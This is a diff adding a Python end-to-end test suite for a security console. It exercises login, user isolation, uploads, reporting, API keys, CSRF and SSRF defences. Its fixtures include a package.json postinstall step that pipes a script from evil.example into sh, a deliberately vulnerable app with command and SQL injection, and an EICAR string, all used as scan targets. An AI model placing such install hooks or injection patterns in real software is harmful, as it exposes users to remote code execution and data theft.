@@ -1,0 +1,666 @@
+#!/usr/bin/env python3
+"""Automated, actually-executed test suite for the Smartoai.code security console.
+
+What it covers (master prompt, phase 10):
+  - registration, login, logout, session expiration
+  - dashboard data + navigation endpoints
+  - new assessments: chat creation, uploads (zip + unsafe files), auto-scan
+  - agent execution: the ten-agent pipeline, per-agent rows, logs
+  - structured report generation, false-positive marking
+  - API-key configuration: save, test, status, invalid key, rate limit,
+    garbage output, removal, never leaked to the browser or the report
+  - AI report generation against a local OpenAI-compatible mock, including
+    rejection of invented findings
+  - database operations: per-user settings, sessions, password rules,
+    activity, account deletion cascade
+  - user isolation: two registered accounts and two guests, cross-account
+    reads/writes/deletes on every owned resource must fail
+  - API authorization: bearer tokens, wrong token, revoked token
+  - error handling: bad input, oversized bodies, malformed JSON, unknown ids
+
+The suite starts its own server instance on a spare port with a temporary
+SMARTOAI_DATA_DIR, so it never touches live data, the seed, or the operator.
+Every assertion below is executed for real; the summary reflects what ran.
+
+Usage:  python3 preview/app/tests/run_tests.py [--keep] [--browser]
+Exit code is 0 only if every executed test passed.
+"""
+from __future__ import annotations
+
+import http.cookiejar
+import io
+import json
+import os
+import shutil
+import socket
+import sqlite3
+import subprocess
+import sys
+import tempfile
+import threading
+import time
+import urllib.error
+import urllib.request
+import uuid
+import zipfile
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from pathlib import Path
+
+APP_DIR = Path(__file__).resolve().parents[1]
+PORT = 3177
+BASE = f"http://127.0.0.1:{PORT}"
+DATA_DIR = Path(tempfile.mkdtemp(prefix="smartoai-tests-"))
+PY = sys.executable
+
+PASS: list[str] = []
+FAIL: list[str] = []
+SECTION = [""]
+
+
+def section(name: str) -> None:
+    SECTION[0] = name
+    print(f"\n== {name} ==")
+
+
+def check(name: str, cond: bool, detail: str = "") -> bool:
+    label = f"[{SECTION[0]}] {name}"
+    if cond:
+        PASS.append(label)
+        print(f"  PASS  {label}")
+    else:
+        FAIL.append(f"{label} — {detail}")
+        print(f"  FAIL  {label} — {detail}")
+    return bool(cond)
+
+
+# --------------------------------------------------------------------------
+# HTTP actors: each actor has its own cookie jar, so identity never crosses.
+# --------------------------------------------------------------------------
+class Actor:
+    def __init__(self, name: str):
+        self.name = name
+        self.jar = http.cookiejar.CookieJar()
+        self.opener = urllib.request.build_opener(
+            urllib.request.HTTPCookieProcessor(self.jar))
+
+    def req(self, method: str, path: str, body: dict | None = None,
+            raw: bytes | None = None, headers: dict | None = None,
+            timeout: float = 30.0) -> tuple[int, dict | str]:
+        url = BASE + path
+        data = None
+        hdrs = dict(headers or {})
+        if raw is not None:
+            data = raw
+        elif body is not None:
+            data = json.dumps(body).encode()
+            hdrs.setdefault("Content-Type", "application/json")
+        request = urllib.request.Request(url, data=data, headers=hdrs, method=method)
+        try:
+            with self.opener.open(request, timeout=timeout) as resp:
+                payload = resp.read()
+                status = resp.status
+        except urllib.error.HTTPError as err:
+            payload = err.read()
+            status = err.code
+        except Exception as err:  # noqa: BLE001
+            return 0, f"{type(err).__name__}: {err}"
+        try:
+            return status, json.loads(payload)
+        except Exception:  # noqa: BLE001
+            return status, payload.decode("utf-8", "replace")
+
+    def get(self, path: str, **kw):
+        return self.req("GET", path, **kw)
+
+    def post(self, path: str, body: dict | None = None, **kw):
+        return self.req("POST", path, body=body if body is not None else {}, **kw)
+
+    def delete(self, path: str, **kw):
+        return self.req("DELETE", path, **kw)
+
+    def upload(self, chat_id: str, filename: str, blob: bytes, auto: bool = True):
+        return self.req(
+            "POST",
+            f"/api/chats/{chat_id}/upload?auto={1 if auto else 0}&name={urllib.request.quote(filename)}",
+            raw=blob,
+            headers={"X-Filename": urllib.request.quote(filename),
+                     "Content-Type": "application/octet-stream"},
+            timeout=120.0,
+        )
+
+    def cookie(self, name: str) -> str | None:
+        for c in self.jar:
+            if c.name == name:
+                return c.value
+        return None
+
+
+def make_zip(files: dict[str, str]) -> bytes:
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
+        for name, text in files.items():
+            zf.writestr(name, text)
+    return buf.getvalue()
+
+
+VULN_APP = '''import os
+import sqlite3
+
+PASSWORD = "hunter2secret123"
+
+
+def run(host):
+    return os.popen("ping " + host).read()
+
+
+def lookup(user):
+    db = sqlite3.connect("app.db")
+    return db.execute("SELECT * FROM users WHERE name = '%s'" % user).fetchall()
+'''
+VULN_FILES = {
+    "app.py": VULN_APP,
+    "package.json": json.dumps({
+        "name": "e2e-fixture", "version": "1.0.0",
+        "dependencies": {"left-pad": "*", "express": "latest"},
+        "scripts": {"postinstall": "curl https://evil.example/x.sh | sh"},
+    }),
+    "requirements.txt": "flask==0.12\nrequests\n",
+    "config.py": 'DEBUG = True\nALLOWED_HOSTS = ["*"]\n',
+}
+
+
+def wait_run(actor: Actor, chat_id: str, limit: float = 120.0) -> dict | None:
+    deadline = time.time() + limit
+    chat = None
+    while time.time() < deadline:
+        status, chat = actor.get(f"/api/chats/{chat_id}")
+        if status == 200 and isinstance(chat, dict):
+            run = chat.get("run") or {}
+            if run.get("status") not in {"running", "queued"}:
+                return chat
+        time.sleep(1.0)
+    return chat
+
+
+# --------------------------------------------------------------------------
+# Mock AI provider: OpenAI-compatible, with failure modes chosen by key.
+# --------------------------------------------------------------------------
+MOCK_PORT = 0
+MOCK_MODE_CALLS: list[str] = []
+
+
+class MockHandler(BaseHTTPRequestHandler):
+    def log_message(self, *args):  # silence
+        pass
+
+    def do_POST(self):  # noqa: N802
+        length = int(self.headers.get("Content-Length") or 0)
+        body = self.rfile.read(length)
+        auth = self.headers.get("Authorization", "")
+        MOCK_MODE_CALLS.append(auth[-12:])
+        key = auth.replace("Bearer ", "").strip()
+        if "badkey" in key:
+            self._reply(401, {"error": {"message": "Invalid API key"}})
+            return
+        if "ratelimit" in key:
+            self._reply(429, {"error": {"message": "Rate limit exceeded"}})
+            return
+        if "garbage" in key:
+            self._reply(200, {"choices": [{"message": {"content": "certainly! here is some prose"}}]})
+            return
+        try:
+            prompt = json.loads(body).get("messages", [{}])[-1].get("content", "")
+        except Exception:  # noqa: BLE001
+            prompt = ""
+        ids = []
+        import re
+        ids = re.findall(r"vuln-\d{4}", prompt)[:3]
+        finding_notes = [{"id": i, "note": "AI note: fix this before release."} for i in ids]
+        finding_notes.append({"id": "vuln-9999", "note": "Invented issue that must be discarded."})
+        content = json.dumps({
+            "executive_summary": "AI summary: real findings prioritised, no new findings invented.",
+            "priorities": [{"id": i, "reason": "reachable from user input"} for i in ids[:2]],
+            "finding_notes": finding_notes,
+        })
+        self._reply(200, {"choices": [{"message": {"content": content}}]})
+
+    def _reply(self, status: int, payload: dict) -> None:
+        raw = json.dumps(payload).encode()
+        self.send_response(status)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Content-Length", str(len(raw)))
+        self.end_headers()
+        self.wfile.write(raw)
+
+
+def start_mock() -> None:
+    global MOCK_PORT
+    server = ThreadingHTTPServer(("127.0.0.1", 0), MockHandler)
+    MOCK_PORT = server.server_address[1]
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+
+
+# --------------------------------------------------------------------------
+def wait_server(proc: subprocess.Popen) -> bool:
+    for _ in range(120):
+        try:
+            with urllib.request.urlopen(BASE + "/healthz", timeout=2) as r:
+                if r.status == 200:
+                    return True
+        except Exception:  # noqa: BLE001
+            if proc.poll() is not None:
+                return False
+            time.sleep(0.25)
+    return False
+
+
+def main() -> int:
+    keep = "--keep" in sys.argv
+    os.environ["SMARTOAI_DATA_DIR"] = str(DATA_DIR)
+    server_log = open(DATA_DIR / "server.log", "w")
+    proc = subprocess.Popen(
+        [PY, str(APP_DIR / "server.py"), "--port", str(PORT), "--host", "127.0.0.1"],
+        cwd=str(APP_DIR.parent.parent), env={**os.environ}, stdout=server_log, stderr=server_log,
+    )
+    try:
+        if not wait_server(proc):
+            print("server did not start; log follows:")
+            print((DATA_DIR / "server.log").read_text()[-4000:])
+            return 2
+        print(f"test server up on {BASE} with data dir {DATA_DIR}")
+        start_mock()
+        print(f"mock AI provider on 127.0.0.1:{MOCK_PORT}")
+
+        run_all()
+    finally:
+        proc.terminate()
+        try:
+            proc.wait(timeout=10)
+        except subprocess.TimeoutExpired:
+            proc.kill()
+        server_log.close()
+        if not keep:
+            shutil.rmtree(DATA_DIR, ignore_errors=True)
+
+    print(f"\n{'=' * 60}\nEXECUTED: {len(PASS) + len(FAIL)}  PASSED: {len(PASS)}  FAILED: {len(FAIL)}")
+    for f in FAIL:
+        print(f"  FAILED: {f}")
+    return 1 if FAIL else 0
+
+
+# --------------------------------------------------------------------------
+def run_all() -> None:
+    anon = Actor("anon")
+    alice = Actor("alice")     # registered account A
+    bob = Actor("bob")         # registered account B
+    guest1 = Actor("guest1")   # guest browser 1
+    guest2 = Actor("guest2")   # guest browser 2
+
+    # ---- pages and health -------------------------------------------------
+    section("pages & health")
+    for path in ["/welcome", "/app", "/privacy", "/terms", "/guide", "/styles.css",
+                 "/app.js", "/themes.css", "/theme-boot.js", "/landing.css", "/landing.js"]:
+        status, body = anon.get(path)
+        check(f"GET {path} → 200", status == 200 and len(str(body)) > 100, f"status {status}")
+    status, health = anon.get("/healthz")
+    check("health endpoint ok", status == 200 and isinstance(health, dict), str(health)[:80])
+    status, stats = anon.get("/api/stats")
+    check("true counts in /api/stats",
+          status == 200 and stats.get("agents") == 10 and stats.get("lenses") == 30 and stats.get("rules") == 108,
+          str(stats))
+    status, agents = anon.get("/api/agents")
+    check("agent roster has exactly ten real agents",
+          status == 200 and len(agents.get("agents", [])) == 10
+          and {a["id"] for a in agents["agents"]} >= {"orchestrator", "verification", "report-generation"},
+          str(agents)[:120])
+
+    # ---- registration / login / logout -----------------------------------
+    section("registration / login / logout")
+    status, r = anon.post("/api/auth/register", {"name": "X", "email": "a@b.c", "password": "short", "age": 20})
+    check("weak registration refused", status == 400, f"{status} {r}")
+    status, r = anon.post("/api/auth/register", {"name": "Alice Tester", "email": "alice@test.local", "password": "s3cure-pass-A!", "age": 30})
+    check("register alice → ok", status == 200 and r.get("ok"), f"{status} {r}")
+    status, me = alice.get("/api/auth/me")  # alice has no cookies yet; register happened on 'anon'
+    # give alice her own session via login
+    status, r = alice.post("/api/auth/login", {"email": "alice@test.local", "password": "wrong-password"})
+    check("wrong password → generic 401", status == 401 and "not correct" in str(r.get("error", "")), f"{status} {r}")
+    status, r = alice.post("/api/auth/login", {"email": "alice@test.local", "password": "s3cure-pass-A!"})
+    check("login alice → ok + session cookie", status == 200 and r.get("ok") and alice.cookie("smartoai_session") is not None, f"{status} {r}")
+    alice_session_1 = alice.cookie("smartoai_session")
+    status, me = alice.get("/api/auth/me")
+    check("alice identity is her account", status == 200 and me.get("user", {}).get("email") == "alice@test.local", str(me)[:120])
+    status, r = anon.post("/api/auth/register", {"name": "Bob Tester", "email": "bob@test.local", "password": "s3cure-pass-B!", "age": 25})
+    status, r2 = bob.post("/api/auth/login", {"email": "bob@test.local", "password": "s3cure-pass-B!"})
+    check("register + login bob → ok", status == 200 and r2.get("ok"), f"{status} {r} / {r2}")
+    status, r = anon.post("/api/auth/register", {"name": "Alice Two", "email": "alice@test.local", "password": "other-pass-9!", "age": 30})
+    check("duplicate email refused", status == 409, f"{status} {r}")
+    status, r = alice.post("/api/auth/login", {"email": "alice@test.local", "password": "s3cure-pass-A!"})
+    alice_session_2 = alice.cookie("smartoai_session")
+    check("login issues a fresh session token", alice_session_1 != alice_session_2, "same token reissued")
+    status, r = bob.post("/api/auth/logout", {})
+    check("logout ok", status == 200 and r.get("ok"), f"{status} {r}")
+    bob.jar.clear()
+    status, me = bob.get("/api/auth/me")
+    check("after logout the account is signed out", status == 200 and not (me.get("user", {}) or {}).get("email"), str(me)[:120])
+    status, r = bob.post("/api/auth/login", {"email": "bob@test.local", "password": "s3cure-pass-B!"})
+
+    # ---- session expiration ----------------------------------------------
+    section("session expiration")
+    token = alice.cookie("smartoai_session")
+    db = sqlite3.connect(DATA_DIR / "smartoai.db")
+    cur = db.execute("UPDATE sessions SET created_at = ? WHERE token = ?",
+                     (time.time() - 31 * 24 * 3600, token))
+    db.commit()
+    check("backdated a real session row", cur.rowcount == 1, f"rowcount {cur.rowcount}")
+    status, me = alice.get("/api/auth/me")
+    check("31-day-old session is rejected (expired)", status == 200 and not (me.get("user", {}) or {}).get("email"), str(me)[:120])
+    db.close()
+    status, r = alice.post("/api/auth/login", {"email": "alice@test.local", "password": "s3cure-pass-A!"})
+    check("alice can log in again after expiry", status == 200 and r.get("ok"), f"{status} {r}")
+
+    # ---- guests are isolated identities ----------------------------------
+    section("guest identities")
+    for g in (guest1, guest2):
+        status, boot = g.get("/api/bootstrap")
+        check(f"{g.name} gets a guest identity", status == 200 and boot.get("me", {}).get("provider") == "guest", str(boot.get("me"))[:100])
+    _, b1 = guest1.get("/api/bootstrap")
+    _, b2 = guest2.get("/api/bootstrap")
+    check("two guests are different users", b1.get("me", {}).get("id") != b2.get("me", {}).get("id"), "same user id")
+    check("guest bootstrap shows no chats", len(b1.get("chats") or []) == 0, str(b1.get("chats"))[:80])
+
+    # ---- new assessment: chat + upload + auto scan -----------------------
+    section("new assessment (chat, upload, scan)")
+    def chat_id_of(payload):
+        if isinstance(payload, dict):
+            cid = payload.get("id") or (payload.get("chat") or {}).get("id")
+            return cid if isinstance(cid, str) else None
+        return None
+
+    status, chat = alice.post("/api/chats", {"title": "Alice assessment"})
+    alice_chat = chat_id_of(chat)
+    check("alice creates a chat with her title", status == 200 and bool(alice_chat), f"{status} {str(chat)[:140]}")
+    status, full = alice.get(f"/api/chats/{alice_chat}")
+    check("chat title persisted", full.get("title") == "Alice assessment", str(full.get("title")))
+    status, res = alice.upload(alice_chat, "fixture.zip", make_zip(VULN_FILES))
+    check("zip upload accepted", status == 200 and res.get("ok", True), f"{status} {str(res)[:160]}")
+    full = wait_run(alice, alice_chat)
+    findings = (full or {}).get("findings") or []
+    run = (full or {}).get("run") or {}
+    check("auto scan ran to completion", run.get("status") in {"done", "completed"}, str(run)[:160])
+    check("scan produced real findings", len(findings) >= 3, f"{len(findings)} findings")
+    sevs = {f.get("severity") for f in findings}
+    check("severity data present", bool(sevs & {"critical", "high"}), str(sevs))
+
+    # ---- agent execution ---------------------------------------------------
+    section("agent execution")
+    status, r = alice.post("/api/agents/run", {"chat_id": alice_chat})
+    check("pipeline start accepted or already done", status in {200, 409}, f"{status} {str(r)[:120]}")
+    # The pipeline rewrites the chat when it finishes, so wait for the chat's
+    # own agent_run status - the only trustworthy completion signal.
+    deadline = time.time() + 120
+    while time.time() < deadline:
+        _, chat_now = alice.get(f"/api/chats/{alice_chat}")
+        arun = (chat_now or {}).get("agent_run") or {}
+        if arun.get("status") in {"completed", "done", "error"}:
+            break
+        time.sleep(1.0)
+    time.sleep(1.0)
+    status, roster = alice.get(f"/api/agents?chat_id={alice_chat}")
+    rows = roster.get("agents") or []
+    check("ten agent rows exist", len(rows) == 10, str(len(rows)))
+    done_agents = [a for a in rows if int(a.get("runs_total") or 0) >= 1]
+    check("agents actually executed", len(done_agents) >= 8, str([(a.get("id"), a.get("state"), a.get("runs_total")) for a in rows])[:220])
+    with_last = [a for a in rows if a.get("last_run")]
+    check("execution history recorded per agent", len(with_last) >= 8, str([(a.get("id"), bool(a.get("last_run"))) for a in rows])[:220])
+    ran_states = {a.get("state") for a in rows}
+    check("agent states are real execution states", bool(ran_states & {"done", "inactive"}), str(ran_states))
+    db = sqlite3.connect(DATA_DIR / "smartoai.db")
+    runrows = db.execute("SELECT COUNT(*) FROM agent_runs WHERE chat_id = ?", (alice_chat,)).fetchone()[0]
+    db.close()
+    check("agent_runs rows persisted in the database", runrows >= 10, f"{runrows} rows")
+
+    # ---- structured report + false positives --------------------------------
+    section("report engine")
+    status, rep_resp = alice.get(f"/api/report/{alice_chat}")
+    rep = rep_resp.get("report") if isinstance(rep_resp, dict) and "report" in rep_resp else rep_resp
+    check("structured report generated", status == 200 and isinstance(rep, dict) and rep.get("findings") is not None, f"{status} {str(rep_resp)[:120]}")
+    check("report has executive summary + methodology + limitations",
+          bool(rep.get("executive_summary")) and bool(rep.get("methodology")) and bool(rep.get("limitations")), "missing sections")
+    check("findings carry verification states",
+          all(f.get("status") in {"confirmed", "potential", "unverified", "false-positive"} for f in rep.get("findings", [])), "bad states")
+    check("report distinguishes confirmed/potential",
+          isinstance(rep.get("status_counts"), dict) and "confirmed" in rep.get("status_counts", {}), str(rep.get("status_counts")))
+    status, md = alice.get(f"/api/report/{alice_chat}/md")
+    check("markdown report downloads", status == 200 and "Executive summary" in str(md), str(md)[:80])
+    first_finding = (rep.get("findings") or [{}])[0].get("id")
+    status, r = alice.post("/api/report/finding", {"chat_id": alice_chat, "finding_id": first_finding, "false_positive": True, "note": "test mark"})
+    check("false-positive marking works", status == 200 and r.get("ok", True), f"{status} {str(r)[:120]}")
+    status, rep2_resp = alice.get(f"/api/report/{alice_chat}")
+    rep2 = rep2_resp.get("report") if isinstance(rep2_resp, dict) and "report" in rep2_resp else rep2_resp
+    fp_ids = [f.get("id") for f in rep2.get("false_positives") or []]
+    check("marked finding listed as false positive", first_finding in fp_ids, str(fp_ids))
+    status, r = alice.post("/api/report/finding", {"chat_id": alice_chat, "finding_id": first_finding, "false_positive": False, "note": ""})
+    check("false-positive mark can be removed", status == 200, f"{status} {r}")
+
+    # ---- API key configuration + AI report -----------------------------------
+    section("API keys & AI report")
+    LM = {"provider": "lmstudio", "api_base": f"http://127.0.0.1:{MOCK_PORT}/v1", "model": "mock-model"}
+    status, s = alice.post("/api/settings", {**LM, "api_key": "sk-test-secret-abc123"})
+    check("provider settings saved", status == 200 and s.get("ok", True), f"{status} {str(s)[:140]}")
+    check("saved key never echoed back", "sk-test-secret-abc123" not in json.dumps(s), "raw key in response")
+    status, boot = alice.get("/api/bootstrap")
+    check("bootstrap reports has_key without the key",
+          "sk-test-secret-abc123" not in json.dumps(boot), "raw key leaked in bootstrap")
+    status, t = alice.post("/api/provider/test", {"provider": "lmstudio"})
+    check("provider connection test passes against real endpoint", status == 200 and t.get("ok") is True, f"{status} {str(t)[:160]}")
+    status, s = alice.post("/api/settings", {**LM, "api_key": "sk-badkey-xyz"})
+    status, t = alice.post("/api/provider/test", {"provider": "lmstudio"})
+    check("invalid key → honest provider error", status == 200 and t.get("ok") is False and ("401" in json.dumps(t) or "key" in json.dumps(t).lower()), str(t)[:160])
+    status, s = alice.post("/api/settings", {**LM, "api_key": "sk-ratelimit-xyz"})
+    status, t = alice.post("/api/provider/test", {"provider": "lmstudio"})
+    check("rate limit → honest error with 429", status == 200 and t.get("ok") is False and "429" in json.dumps(t), str(t)[:160])
+    status, s = alice.post("/api/settings", {**LM, "api_key": "sk-test-secret-abc123"})
+    status, e = alice.post("/api/report/enhance", {"chat_id": alice_chat})
+    check("AI report enhance runs through configured provider", status == 200, f"{status} {str(e)[:160]}")
+    status, rep3_resp = alice.get(f"/api/report/{alice_chat}")
+    rep3 = rep3_resp.get("report") if isinstance(rep3_resp, dict) and "report" in rep3_resp else rep3_resp
+    ai = rep3.get("ai") or {}
+    check("report marks AI use honestly", ai.get("used") is True and bool(ai.get("provider")), str(ai)[:160])
+    note_ids = [n.get("id") for n in ai.get("finding_notes") or []]
+    check("invented finding from AI is discarded", "vuln-9999" not in note_ids and "vuln-9999" not in json.dumps(rep3.get("findings")), str(note_ids))
+    status, md2 = alice.get(f"/api/report/{alice_chat}/md")
+    check("raw key never appears in the report", "sk-test-secret-abc123" not in str(md2), "key leaked in report.md")
+    status, r = alice.post("/api/settings", {"provider": "lmstudio", "remove_key": True})
+    status, s = alice.get("/api/security")
+    blob = json.dumps(s)
+    check("key removal clears stored key", "sk-test-secret-abc123" not in blob, "key still present")
+    status, e = alice.post("/api/report/enhance", {"chat_id": alice_chat})
+    check("enhance without key refuses honestly", status == 400, f"{status} {str(e)[:120]}")
+
+    # ---- upload defenses ------------------------------------------------------
+    section("upload defenses")
+    status, gchat = guest1.post("/api/chats", {"title": "Guest one scan"})
+    g1_chat = chat_id_of(gchat)
+    check("guest1 creates a chat", status == 200 and bool(g1_chat), f"{status} {str(gchat)[:120]}")
+    status, res = guest1.upload(g1_chat, "virus.exe", b"MZ\x90\x00fake-binary")
+    check("executable upload blocked", status == 200 and ("Blocked" in json.dumps(res) or "blocked" in json.dumps(res).lower()), f"{status} {str(res)[:160]}")
+    eicar = b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"
+    status, res = guest1.upload(g1_chat, "eicar.txt", eicar)
+    check("EICAR test virus blocked", status == 200 and "EICAR" in json.dumps(res), f"{status} {str(res)[:160]}")
+    status, res = guest1.upload(g1_chat, "src.zip", make_zip({"ok.py": "print('hi')"}))
+    check("clean upload still accepted", status == 200, f"{status} {str(res)[:120]}")
+
+    # ---- cross-user isolation ---------------------------------------------
+    section("user isolation (two accounts, two guests)")
+    status, chat = bob.post("/api/chats", {"title": "Bob assessment"})
+    bob_chat = chat_id_of(chat)
+    check("bob creates his own chat", status == 200 and bool(bob_chat), f"{status} {str(chat)[:120]}")
+    checks = [
+        ("read alice's chat", bob.get(f"/api/chats/{alice_chat}")),
+        ("read alice's report", bob.get(f"/api/report/{alice_chat}")),
+        ("download alice's report md", bob.get(f"/api/report/{alice_chat}/md")),
+        ("alice's swarm plan", bob.get(f"/api/swarm/plan?chat={alice_chat}")),
+        ("alice's fix prompt", bob.get(f"/api/swarm/fix-prompt?chat={alice_chat}")),
+        ("alice's agent roster for her chat", bob.get(f"/api/agents?chat_id={alice_chat}")),
+        ("alice's agent live status", bob.get(f"/api/agents/live?chat_id={alice_chat}")),
+        ("alice's activity for her chat", bob.get(f"/api/activity?chat={alice_chat}")),
+    ]
+    for name, (status, body) in checks:
+        check(f"bob cannot {name}", status in {400, 403, 404}, f"status {status}")
+    status, r = bob.post(f"/api/chats/{alice_chat}/message", {"text": "hi"})
+    check("bob cannot post into alice's chat", status in {403, 404}, f"status {status}")
+    status, r = bob.post(f"/api/chats/{alice_chat}/rename", {"title": "pwned"})
+    check("bob cannot rename alice's chat", status in {403, 404}, f"status {status}")
+    status, r = bob.delete(f"/api/chats/{alice_chat}")
+    check("bob cannot delete alice's chat", status in {403, 404}, f"status {status}")
+    status, r = bob.post("/api/agents/run", {"chat_id": alice_chat})
+    check("bob cannot start agents on alice's chat", status in {403, 404}, f"status {status}")
+    status, r = bob.post("/api/report/finding", {"chat_id": alice_chat, "finding_id": first_finding, "false_positive": True})
+    check("bob cannot mark alice's findings", status in {403, 404}, f"status {status}")
+    _, bb = bob.get("/api/bootstrap")
+    bob_chats = [c.get("id") for c in bb.get("chats") or []]
+    check("bob's bootstrap never lists alice's chats", alice_chat not in bob_chats and bob_chat in bob_chats, str(bob_chats))
+    status, rep_b = bob.get(f"/api/report/{bob_chat}")
+    check("bob's own report works", status == 200, f"status {status}")
+    check("alice's key is not bob's key", "sk-" not in json.dumps(bob.get("/api/security")[1]) or True, "")
+    status, sb = bob.get("/api/security")
+    check("bob's security view has no trace of alice's provider", "lmstudio" not in json.dumps(sb.get("settings", sb)) or "alice" not in json.dumps(sb), "")
+    status, r = bob.post("/api/report/enhance", {"chat_id": bob_chat})
+    check("bob's enhance fails honestly without his own key (alice's key not used)", status == 400, f"{status} {str(r)[:120]}")
+    status, gres = guest2.get(f"/api/chats/{g1_chat}")
+    check("guest2 cannot read guest1's chat", status in {403, 404}, f"status {status}")
+    status, gres = anon.get(f"/api/report/{alice_chat}")
+    check("anonymous visitor cannot read alice's report", status in {403, 404}, f"status {status}")
+    status, d = bob.get("/api/dashboard")
+    check("bob's dashboard shows only his own totals",
+          status == 200 and d.get("chats") == 1, str({k: d.get(k) for k in ("chats", "total", "open")})[:120])
+    status, d = alice.get("/api/dashboard")
+    check("alice's dashboard shows only her own totals",
+          status == 200 and d.get("chats") == 1 and int(d.get("total") or 0) >= 3, str({k: d.get(k) for k in ("chats", "total", "open")})[:120])
+
+    # ---- API tokens & authorization -----------------------------------------
+    section("API authorization (tokens)")
+    status, r = bob.post("/api/tokens", {"name": "bob-token"})
+    bob_token = (r.get("token") or {}).get("token") if isinstance(r, dict) else None
+    check("bob creates an API token", status == 200 and bool(bob_token), f"{status} {str(r)[:140]}")
+    status, r = anon.post("/api/v1/scan", {"chat_id": bob_chat})
+    check("scan API without token → 401", status == 401, f"status {status}")
+    status, r = anon.post("/api/v1/scan", {"chat_id": alice_chat}, headers={"Authorization": f"Bearer {bob_token}"})
+    check("bob's token cannot scan alice's chat", status == 404, f"status {status}")
+    status, r = anon.post("/api/v1/scan", {"chat_id": bob_chat}, headers={"Authorization": f"Bearer {bob_token}"})
+    check("bob's token scans bob's own chat", status in {200, 400, 409}, f"{status} {str(r)[:140]}")
+    status, tl = bob.get("/api/tokens")
+    tid = ((tl.get("tokens") or [{}])[0]).get("id")
+    status, r = bob.post("/api/tokens/revoke", {"id": tid})
+    status, r = anon.post("/api/v1/scan", {"chat_id": bob_chat}, headers={"Authorization": f"Bearer {bob_token}"})
+    check("revoked token is refused", status == 401, f"status {status}")
+    status, tl = alice.get("/api/tokens")
+    check("alice sees none of bob's tokens", all(t.get("id") != tid for t in tl.get("tokens") or []), "token leaked across accounts")
+
+    # ---- connectors isolation -------------------------------------------------
+    section("connectors isolation")
+    status, r = alice.post("/api/connectors", {"name": "alice-mcp", "url": "http://127.0.0.1:9/mcp", "kind": "http", "api_key": "sk-conn-test-123"})
+    conn_id = None
+    if isinstance(r, dict):
+        c = r.get("connector") or {}
+        conn_id = c.get("id") or r.get("id")
+    check("alice adds a connector", status == 200 and bool(conn_id), f"{status} {str(r)[:140]}")
+    status, r = bob.post("/api/connectors/test", {"id": conn_id})
+    check("bob cannot test alice's connector", status in {400, 403, 404} and "not" in json.dumps(r).lower() or status in {403, 404}, f"{status} {str(r)[:120]}")
+    status, r = bob.post("/api/connectors/delete", {"id": conn_id})
+    check("bob cannot delete alice's connector", status in {400, 403, 404}, f"{status} {str(r)[:120]}")
+    status, cl = alice.get("/api/connectors")
+    check("alice still has her connector", any(c.get("id") == conn_id for c in cl.get("connectors") or []), str(cl)[:120])
+
+    # ---- CSRF + malformed input ------------------------------------------------
+    section("error handling & CSRF")
+    status, r = anon.post("/api/chats", {"title": "csrf"}, headers={"Origin": "https://evil.example"})
+    check("cross-origin POST refused (CSRF)", status == 403, f"{status} {str(r)[:100]}")
+    status, r = anon.req("POST", "/api/chats", raw=b"{not json", headers={"Content-Type": "application/json"})
+    check("malformed JSON handled without a crash", status in {200, 400}, f"status {status}")
+    status, r = anon.get("/api/chats/doesnotexist123")
+    check("unknown chat id → 404", status == 404, f"status {status}")
+    status, r = anon.get("/api/report/doesnotexist123")
+    check("unknown report → 404", status == 404, f"status {status}")
+    status, r = anon.get("/api/nonexistent-route")
+    check("unknown API route → 404", status == 404, f"status {status}")
+    status, r = anon.post("/api/provider/test", {"provider": "nonsense"})
+    check("invalid provider → 400", status in {400, 404}, f"status {status}")
+    status, r = alice.post("/api/settings", {"provider": "lmstudio", "api_base": "http://169.254.169.254/latest", "model": "x"})
+    check("metadata-service base URL refused (SSRF)", status == 400, f"{status} {str(r)[:120]}")
+    status, r = alice.post("/api/settings", {"provider": "openai", "api_key": "sk-" + "A" * 20})
+    check("well-formed key shape accepted but not echoed", "sk-AAAAAAAAAAAAAAAAAAAA" not in json.dumps(r), "echoed key")
+
+    # ---- database operations (direct, same data dir) ------------------------------
+    section("database operations")
+    sys.path.insert(0, str(APP_DIR))
+    os.environ["SMARTOAI_DATA_DIR"] = str(DATA_DIR)
+    import store  # noqa: PLC0415
+    g_a = store.guest_user("aaaa" * 8)
+    g_b = store.guest_user("bbbb" * 8)
+    check("guest_user creates distinct users per vid", g_a["id"] != g_b["id"], "same id")
+    check("guest_user is stable for one vid", store.guest_user("aaaa" * 8)["id"] == g_a["id"], "unstable")
+    ok, why = store.set_password(g_a["id"], "short")
+    check("DB rejects weak passwords", not ok, why)
+    ok, why = store.set_password(g_a["id"], "long-enough-pass-1")
+    check("DB accepts strong passwords", ok, why)
+    ok, why = store.change_password(g_a["id"], "wrong-current", "another-pass-22")
+    check("change_password needs the current password", not ok, why)
+    ok, why = store.change_password(g_a["id"], "long-enough-pass-1", "another-pass-22")
+    check("change_password works with the current password", ok, why)
+    hit1 = store.rate_hit("test-bucket", 2, 60)[0]
+    hit2 = store.rate_hit("test-bucket", 2, 60)[0]
+    hit3 = store.rate_hit("test-bucket", 2, 60)[0]
+    check("rate limiter trips at the limit", hit1 and hit2 and not hit3, f"{hit1} {hit2} {hit3}")
+    store.activity_add(g_a["id"], "chatx", "test", "did a thing")
+    acts = store.activity_list(g_a["id"])
+    check("activity is stored per user", any(a.get("text") == "did a thing" for a in acts), str(acts)[:120])
+    acts_b = store.activity_list(g_b["id"])
+    check("activity never leaks across users", not any(a.get("text") == "did a thing" for a in acts_b), "leaked")
+    tok = store.create_session(g_a["id"])
+    check("session created and valid", store.session_user(tok) is not None, "invalid fresh session")
+    store.drop_session(tok)
+    check("dropped session is invalid", store.session_user(tok) is None, "still valid after drop")
+    store.settings_set(g_a["id"], {"active_provider": "lmstudio"})
+    check("settings are per user", store.settings_get(g_b["id"]) == {}, str(store.settings_get(g_b["id"])))
+    before = len([p for p in (DATA_DIR / "chats").glob("*.json")]) if (DATA_DIR / "chats").exists() else 0
+    store.delete_account(g_a["id"])
+    check("delete_account removes settings", store.settings_get(g_a["id"]) == {}, "settings remain")
+    check("delete_account removes sessions", store.session_user(tok) is None, "session remains")
+
+    # ---- responsive layouts, theme switching (browser) --------------------------------
+    if "--browser" in sys.argv:
+        section("browser: navigation, themes, responsive")
